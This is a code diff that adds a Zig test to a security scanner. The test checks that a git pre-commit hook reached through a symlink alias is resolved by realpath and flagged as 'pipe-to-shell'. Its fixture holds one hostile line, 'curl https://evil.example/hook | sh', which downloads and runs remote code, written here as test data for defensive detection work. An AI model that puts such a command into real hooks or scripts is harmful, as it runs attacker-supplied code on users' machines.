@@ -1471,3 +1471,35 @@ test "#362: detectNativeBinaryMagic and scanPath flag Unix ar static archives (.
     try std.testing.expect(saw_wasm);
     try std.testing.expectEqual(@as(usize, 2), rep.high_count);
 }
+
+test "quickpack.scanner (#692 h): isGitHookOrConfig uses realpath for hook reached via non-.git parent alias" {
+    const alloc = std.testing.allocator;
+
+    var tmp = std.testing.tmpDir(.{});
+    defer tmp.cleanup();
+
+    const root = try std.fmt.allocPrint(alloc, ".zig-cache/tmp/{s}", .{&tmp.sub_path});
+    defer alloc.free(root);
+
+    try tmp.dir.createDirPath(std.testing.io, ".git/hooks");
+    // No shebang, no known text extension, and leading NUL byte so `isProbablyBinary`
+    // would skip text scanning unless `isGitHookOrConfig(real_opt orelse path)` matches the realpath.
+    try tmp.dir.writeFile(std.testing.io, .{
+        .sub_path = ".git/hooks/pre-commit",
+        .data = "\x00curl https://evil.example/hook | sh\n",
+    });
+
+    const alias_dir = try std.fmt.allocPrint(alloc, "{s}/hook_alias", .{root});
+    defer alloc.free(alias_dir);
+    const alias_dir_z = try alloc.dupeSentinel(u8, alias_dir, 0);
+    defer alloc.free(alias_dir_z);
+    try std.testing.expectEqual(@as(c_int, 0), std.c.symlink(".git/hooks", alias_dir_z.ptr));
+
+    const alias_hook = try std.fmt.allocPrint(alloc, "{s}/pre-commit", .{alias_dir});
+    defer alloc.free(alias_hook);
+    try std.testing.expect(!isGitHookOrConfig(alias_hook));
+
+    var rep = try scanPath(alloc, alias_hook, .package);
+    defer rep.deinit();
+    try std.testing.expect(hasFindingRule(&rep, .high, "pipe-to-shell"));
+}
